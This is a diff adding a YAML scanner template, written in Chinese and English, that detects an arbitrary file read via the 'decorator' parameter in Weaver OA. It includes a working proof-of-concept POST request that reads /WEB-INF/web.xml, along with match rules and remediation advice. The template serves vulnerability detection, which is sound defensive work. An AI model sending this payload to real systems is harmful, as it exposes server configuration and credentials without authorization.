@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-weaver-decorator-fileread
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "decorator=%2FWEB-INF%2Fweb.xml&confirm=true"
+    AdditionalParams: ''
+    Remark: 'decorator 参数未过滤，直接包含 WEB-INF/web.xml'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      servlet-name
+      servlet-class
+      filter-name
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: '泛微'
+Lang: [java]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微 OA decorator 接口任意文件读取
+    Description: |
+      泛微 OA（e-message/移动管理等）首页 decorator 参数未过滤即作为页面包含路径，攻击者提交 /WEB-INF/web.xml 即可读取部署描述符，进而获取 Servlet 配置、数据源等敏感信息。
+      判定依据：响应同时包含 servlet-name、servlet-class、filter-name 等 web.xml 特有标签（contains 多关键字），非仅凭 200。
+      已知边界：仅验证 web.xml 读取场景；同根因的其它泛微产品部署使用同一接口，读其他路径的变体不重复覆盖。
+    Solution: |
+      升级泛微官方补丁；对 decorator 参数做白名单校验，禁止包含 WEB-INF 路径。
+    AffectedProducts: 泛微 OA 系列
+  en:
+    Name: Weaver OA decorator Endpoint Arbitrary File Read
+    Description: |
+      The decorator parameter on Weaver OA (e-message/mobile management etc.) home page is used as an include path unfiltered; submitting /WEB-INF/web.xml reads the deployment descriptor including servlet and datasource configuration.
+      Detection: response containing servlet-name, servlet-class and filter-name together (web.xml-specific tags), not status-code-only.
+      Limits: web.xml read only; same-root-cause variants on other paths are not duplicated.
+    Solution: |
+      Apply Weaver patch; whitelist the decorator parameter and reject WEB-INF paths.
+    AffectedProducts: Weaver OA
